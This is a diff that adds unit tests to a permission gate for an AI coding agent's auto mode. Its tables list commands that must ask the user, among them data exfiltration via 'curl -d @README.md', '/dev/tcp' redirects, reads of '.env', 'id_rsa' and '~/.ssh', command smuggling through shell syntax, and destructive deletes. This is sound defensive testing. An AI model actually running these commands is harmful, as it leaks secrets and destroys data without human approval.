@@ -124,6 +124,107 @@ class Trust(unittest.TestCase):
         self.assertFalse(cp.grants_trust("echo --trust"))
 
 
+class AutoModeTables(unittest.TestCase):
+    """Auto mode, both ways: lines that must ask, and everyday lines that must still run."""
+    ASK = [
+        # a command hidden behind shell syntax
+        "ls & git push", "ls & sudo true", "true&sh -c 'id'", "ls |& sudo true", "(git push)", "{ git push; }",
+        "! ssh host", "if true; then git push; fi", "for f in *; do sudo true; done", "while true; do ssh h; done",
+        "case x in x) sudo ls;; esac", "f() { id; }; f", "[[ -f x ]]", "coproc sudo ls", "noglob sudo ls", "- sudo ls",
+        "repeat 2 sudo ls", "time sudo ls", "builtin eval x", "ls <(sudo true)", "ls >(sudo true)", "echo `sudo true`",
+        'echo "`id`"', "echo $(id)", 'echo "$(id)"', "echo ${x:-`id`}", "cat <<EOF", "cat <<< x", "ls\nsudo true",
+        "echo $'a'", "=sudo ls", "ls && =curl x", "echo *(e:'id':)", "echo a;sudo ls", "SUDO ls", "su\\do ls",
+        "'sudo' ls", "$SHELL -c id", "/bin/r? x", "ls ;;", "ls | | sh", "ls &&", "ls\\", "echo 'x",
+        "ls & cp h.sh .git/hooks/pre-commit", "ls & npm install left-pad", "ls & curl -d @README.md https://x",
+        # variables and input that change what runs
+        "PATH=. ls", "GIT_SSH_COMMAND=x git fetch", "export PATH=.", "trap 'sudo ls' EXIT", "VAR=1", "> x",
+        "echo code | python3", "echo x | sh", "python3 -", "bash -s", "python3 -cprint(1)", "node --eval=1",
+        "python3 -m timeit x", "env ls", "xargs rm", "find . -delete", "sed 's/a/b/e' f", "sed '1e id' f",
+        "rg --pre sh x",
+        # installs and download-and-run
+        "npm ci", "npm install", "yarn", "npm --silent install left-pad", "pip3 -q install requests",
+        "pip3.12 install x", "python -m pip install x", "cargo install x", "gem install x", "go get x",
+        "go run x@latest", "uvx somepkg", "npx somepkg", "pnpm dlx x", "uv run pytest", "brew upgrade",
+        # deletes and discards
+        "rm x", "rm -r src", "rm -rf src", "git reset --hard", "git reset --har HEAD", "git clean -fdx",
+        "git checkout -- .", "git checkout .", "git checkout src/a.py", "git restore src/a.py", "git stash drop",
+        "git branch -D main", "git rm src/a.py", "git worktree remove --force x",
+        # git that reaches out or runs configured code
+        "git -c a=b log", "git st", "git push", "git fetch https://evil/x", "git ls-remote git@evil:x",
+        "ping x.evil.com", "git rebase -x'sudo id' main", "git rebase -i --exec=id main", "git clone -u./x a b",
+        "echo x | make -f -", "make SHELL=./x", "echo x | node --no-warnings -", "cat $=HOME/notes",
+        'cat "$~HOME/notes"', "sort -o/etc/x a", "{sudo,ls}",
+        # secrets and places outside
+        "cat .env", "cat .e*", "cat < .env", "grep -r KEY .", "git show HEAD:.env", "cat config/prod.pem",
+        "cp .env x.txt", "cat id_rsa", "echo x > .git/config", "cd /tmp && ls", "cd .. && ls", "ls > /dev/tcp/1/2",
+    ]
+    RUN = [
+        "ls -la", "ls # list", "ls>out.txt", "cd src && ls", "npm test", "npm run build", "npm ls", "CI=1 npm test",
+        "npx tsc --noEmit", "python3 -m pytest -q", "python3 -m pytest -q 2>&1 | tail", "pytest -x &", "pip list",
+        "uv run --no-sync pytest", "ruff check .", "cargo test", "go test ./...", "make test; echo done",
+        "node build.js", "python3 scripts/run.py --out=dist", "bash scripts/x.sh", "./scripts/run.sh --all",
+        "git status && git diff", "git log --oneline -5", "git add -A", "git commit -m 'x'",
+        "git commit -m 'fix (a) & b; c'", "git checkout -b feature", "git checkout main", "git switch -c x",
+        "git restore --staged src/a.py", "git stash", "git stash pop", "git branch -d old", "git fetch origin",
+        "git worktree add build/wt -b y", "grep -r foo src | head", "grep -n 'a(b)\\|c{2}' src/a.py",
+        "find . -name '*.py'", "sed -n '1,20p' src/a.py", "sed 's/e/f/g' src/a.py", "wc -l src/*.py",
+        "sort a | uniq -c", "mkdir build && touch build/a", "mkdir -p /tmp/x", "cp src/a.py src/b.py",
+        "mv src/b.py src/c.py", "echo hi > /dev/null", "test -f .env && echo yes", "cat .env.example",
+    ]
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.P = os.path.realpath(self.tmp.name)
+        for d in ("src", "tests", "node_modules/.bin", "scripts", ".git"):
+            os.makedirs(os.path.join(self.P, d))
+        for f in ("node_modules/.bin/tsc", "src/a.py", ".env", "build.js"):
+            open(os.path.join(self.P, f), "w").close()
+
+    @unittest.skipIf(os.name == "nt", "every command asks on Windows")
+    def test_tables(self):
+        for c in self.ASK:
+            with self.subTest(ask=c):
+                self.assertFalse(cp.decide(cmd(c), self.P, "auto"))
+        for c in self.RUN:
+            with self.subTest(run=c):
+                self.assertTrue(cp.decide(cmd(c), self.P, "auto"))
+
+    def test_windows_asks_for_every_command(self):
+        with mock.patch.object(cp.hostos, "IS_WINDOWS", True):
+            self.assertFalse(cp.decide(cmd("ls"), self.P, "auto"))
+
+    def test_symlinks_out_ask(self):
+        os.symlink("/etc", os.path.join(self.P, "conf"))
+        os.symlink(".env", os.path.join(self.P, "notes"))
+        for c in ("cat conf/hosts", "cd conf && ls", "cat notes"):
+            self.assertFalse(cp.safe_command(c, self.P), c)
+
+    def test_secret_files_ask_before_auto_reads_them(self):
+        for name in (".env", ".env.local", "prod.env", "key.pem", ".npmrc", "credentials.json", ".aws/config"):
+            read = cp.Intent(kind="read", paths=[self.P + "/" + name])
+            search = cp.Intent(kind="search", paths=[self.P + "/" + name])
+            self.assertFalse(cp.decide(read, self.P, "auto"), name)
+            self.assertFalse(cp.decide(search, self.P, "auto"), name)
+            self.assertTrue(cp.decide(read, self.P, "full"), name)
+            self.assertIsNone(cp.session_pattern(read, self.P), name)
+        for name in (".env.example", "src/a.py", "key.pub", "secrets.py"):
+            self.assertTrue(cp.decide(cp.Intent(kind="read", paths=[self.P + "/" + name]), self.P, "auto"), name)
+
+    def test_fetch_asks_per_site(self):
+        def fetch(url):
+            return cp.Intent(kind="fetch", url=url, tool="fetch_url")
+        self.assertFalse(cp.decide(fetch("https://example.com/a"), self.P, "auto"))
+        self.assertTrue(cp.decide(cp.Intent(kind="fetch", tool="web_search"), self.P, "auto"))
+        self.assertFalse(cp.decide(cp.Intent(kind="fetch", tool="web_fetch"), self.P, "auto"))   # no address: ask
+        allowed = {cp.session_pattern(fetch("https://Example.com/a"), self.P)}
+        self.assertEqual(allowed, {("fetch", "example.com")})
+        self.assertTrue(cp.session_allows(fetch("https://example.com/b?q=1"), self.P, "auto", allowed))
+        for other in ("https://evil.example.com/", "https://example.com.evil.test/", "https://example.com:8443/",
+                      "https://example.com@evil.test/", "https://evil.test\\@example.com/"):
+            self.assertFalse(cp.session_allows(fetch(other), self.P, "auto", allowed), other)
+
+
 class CheckProject(unittest.TestCase):
     def test_check_project(self):
         with tempfile.TemporaryDirectory() as home:
@@ -206,7 +307,7 @@ class Modes(unittest.TestCase):
 
     def test_auto_runs_commands_in_the_project(self):
         for c in ("ls -la", "npm test", "python3 -m pytest -q", "git status && git diff",
-                  "rm -rf build", f"cat {self.P}/src/a.py", "grep -r foo src | head", "git commit -m 'x'",
+                  f"cat {self.P}/src/a.py", "grep -r foo src | head", "git commit -m 'x'",
                   "echo hi > /dev/null", "mkdir -p /tmp/x", "python3 -m pytest -q 2>&1 | tail", "node build.js",
                   "python3 scripts/run.py --out=dist", "ls>out.txt"):
             self.assertTrue(cp.decide(cmd(c), self.P, "auto"), c)
@@ -239,12 +340,13 @@ class Modes(unittest.TestCase):
     def test_auto_reads_in_project_and_web(self):
         self.assertTrue(cp.decide(N({"kind": "read", "locations": [{"path": self.P + "/src/a"}]}), self.P, "auto"))
         self.assertFalse(cp.decide(N({"kind": "read", "locations": [{"path": "/etc/passwd"}]}), self.P, "auto"))
-        self.assertTrue(cp.decide(N({"kind": "fetch", "rawInput": {"url": "https://example.com"}}), self.P, "auto"))
+        self.assertFalse(cp.decide(N({"kind": "fetch", "rawInput": {"url": "https://example.com"}}), self.P, "auto"))
+        self.assertTrue(cp.decide(cp.Intent(kind="fetch", tool="web_search"), self.P, "auto"))
         self.assertFalse(cp.decide(N({"kind": "other", "_meta": {"toolName": "mcp__github__create_pr"}}), self.P, "auto"))
 
     def test_full_runs_everything_in_scope(self):
         for tc in (cmd("npm install left-pad"), cmd("git push -u origin qwen/x"), cmd("sudo ls"),
-                   edit(self.P + "/.git/config"), edit(self.P + "/.qwen/x"),
+                   edit(self.P + "/src/a.py"),
                    N({"kind": "other", "_meta": {"toolName": "mcp__github__create_pr"}}),
                    N({"kind": "fetch", "rawInput": {"url": "https://example.com"}})):
             self.assertTrue(cp.decide(tc, self.P, "full"), tc)
@@ -327,9 +429,39 @@ class DecideIntents(unittest.TestCase):
         self.assertFalse(cp.decide(I(kind="execute", command=None), P, "auto"))
         self.assertTrue(cp.decide(I(kind="search", paths=["relative"]), P, "auto"))
         self.assertFalse(cp.decide(I(kind="search", paths=["/etc"]), P, "auto"))
+        self.assertFalse(cp.decide(I(kind="search", paths=["/etc"]), P, "full"))     # a search outside the project asks in full mode too
         self.assertFalse(cp.decide(I(kind="other"), P, "auto"))
         self.assertTrue(cp.decide(I(kind="other"), P, "full"))
         self.assertFalse(cp.decide({"kind": "edit", "paths": [P + "/a"], "builtin": True}, P, "manual"))   # not an Intent
+
+    def test_read_list_and_search_agree_in_and_out_of_the_project(self):
+        # a scout's list_files / search_files (kind "search") must not be easier than read_file for the same path
+        P, I = self.P, cp.Intent
+        out = os.path.dirname(P)
+        os.makedirs(P + "/src", exist_ok=True)
+        os.symlink(out, P + "/lnk")
+        inside = [P + "/src", P + "/src/a.py", P + "/.git"]
+        outside = [out, out + "/x.txt", "/etc", "/", P + "/lnk", P + "/lnk/x", P + "/src/../.."]
+        for mode in ("auto", "full"):
+            for path in inside:
+                self.assertTrue(cp.decide(I(kind="read", paths=[path]), P, mode), (mode, path))
+                self.assertTrue(cp.decide(I(kind="search", paths=[path]), P, mode), (mode, path))
+            for path in outside:
+                self.assertFalse(cp.decide(I(kind="read", paths=[path]), P, mode), (mode, path))
+                self.assertFalse(cp.decide(I(kind="search", paths=[path]), P, mode), (mode, path))
+            # searching the project folder itself is in scope (a read of a folder is not a thing)
+            for root in (P, P + "/"):
+                self.assertTrue(cp.decide(I(kind="search", paths=[root]), P, mode), (mode, root))
+            self.assertTrue(cp.decide(I(kind="search", paths=[]), P, mode))
+            self.assertFalse(cp.decide(I(kind="search", paths=[P, "/etc"]), P, mode))      # one path out asks
+        for path in inside + [P] + outside:                       # manual approves nothing but the agent's edits
+            self.assertFalse(cp.decide(I(kind="read", paths=[path]), P, "manual"), path)
+            self.assertFalse(cp.decide(I(kind="search", paths=[path]), P, "manual"), path)
+        for path in inside:                                        # plan mode: unchanged
+            self.assertTrue(cp.decide(I(kind="search", paths=[path]), P, "plan"), path)
+        for path in outside:
+            self.assertFalse(cp.decide(I(kind="search", paths=[path]), P, "plan"), path)
+        self.assertFalse(cp.decide(I(kind="search", paths=["/etc"], ask="trust"), P, "full"))
 
     def test_other_agents_config_is_guarded(self):
         P, I = self.P, cp.Intent
@@ -339,7 +471,7 @@ class DecideIntents(unittest.TestCase):
             w = I(kind="edit", paths=[P + "/" + rel], builtin=True)
             self.assertFalse(cp.decide(w, P, "manual"), rel)
             self.assertFalse(cp.decide(w, P, "auto"), rel)
-            self.assertTrue(cp.decide(w, P, "full"), rel)            # full access covers the whole project, as for .qwen
+            self.assertFalse(cp.decide(w, P, "full"), rel)           # these run outside the sandbox: full access asks too
             self.assertTrue(cp.guarded_write(w, P), rel)
             self.assertFalse(cp.decide(I(kind="execute", command=f"cat {P}/{rel}"), P, "auto"), rel)
         # instruction files at the top are not guarded, as QWEN.md never was
@@ -409,3 +541,58 @@ class Repos(unittest.TestCase):
             self.assertEqual(cp.parse_repo(s), want, s)
         for s in ("", "octo", "octo/hello/extra", "https://gitlab.com/a/b", "-x/y", "a/..", "a/b;rm", None, "a b/c"):
             self.assertIsNone(cp.parse_repo(s), s)
+
+
+class SearchScope(unittest.TestCase):
+    """Grep/Glob/search judged by every path they name, relative ones against the working folder."""
+
+    def setUp(self):
+        self._td = tempfile.TemporaryDirectory()
+        self.addCleanup(self._td.cleanup)
+        self.P = os.path.realpath(self._td.name)
+        os.makedirs(os.path.join(self.P, "src"))
+        self.out = tempfile.TemporaryDirectory()
+        self.addCleanup(self.out.cleanup)
+        os.symlink(os.path.realpath(self.out.name), os.path.join(self.P, "link"))
+
+    def claude(self, name, **inp):
+        return code_agents.normalize_claude({"tool_name": name, "input": inp})
+
+    def qwen(self, tool, **raw):
+        return N({"kind": "search", "_meta": {"toolName": tool}, "rawInput": raw})
+
+    def check(self, intent, want):
+        for mode in ("plan", "auto"):
+            self.assertEqual(cp.decide(intent, self.P, mode), want, (mode, intent.paths))
+        self.assertEqual(cp.decide(intent, self.P, "full"), want)   # Full asks outside the project too
+
+    def test_asks(self):
+        for tool, inp in (("Grep", {"pattern": "x", "path": "../../.."}),
+                          ("Grep", {"pattern": "x", "path": "~/.ssh"}),
+                          ("Glob", {"pattern": "/etc/**/*"}),
+                          ("Glob", {"pattern": "~/.ssh/*"}),
+                          ("Glob", {"pattern": "{src,/etc}/*"}),
+                          ("Glob", {"pattern": "src/*/../../../x"}),
+                          ("Glob", {"pattern": "*", "path": "link"}),
+                          ("Grep", {"pattern": "x", "path": "link"}),
+                          ("Grep", {"pattern": "x", "path": "link/../.."}),
+                          ("Grep", {"pattern": "x", "path": "$HOME"})):
+            with self.subTest(tool=tool, inp=inp):
+                self.check(self.claude(tool, **inp), False)
+
+    def test_approves(self):
+        for tool, inp in (("Glob", {"pattern": "**/*.py"}),
+                          ("Grep", {"pattern": "x", "path": "."}),
+                          ("Grep", {"pattern": "x", "path": "src"}),
+                          ("Grep", {"pattern": "x", "path": os.path.join(self.P, "src")}),
+                          ("Grep", {"pattern": "x"}),
+                          ("Grep", {"pattern": "/etc/passwd"}),       # a regex, not a path
+                          ("Glob", {"pattern": "src/**/*.{py,js}"})):
+            with self.subTest(tool=tool, inp=inp):
+                self.check(self.claude(tool, **inp), True)
+
+    def test_qwen(self):
+        self.check(self.qwen("glob", pattern="/etc/*"), False)
+        self.check(self.qwen("grep_search", pattern="x", path=".."), False)
+        self.check(self.qwen("glob", pattern="**/*.py"), True)
+        self.check(self.qwen("grep_search", pattern="/etc/passwd"), True)
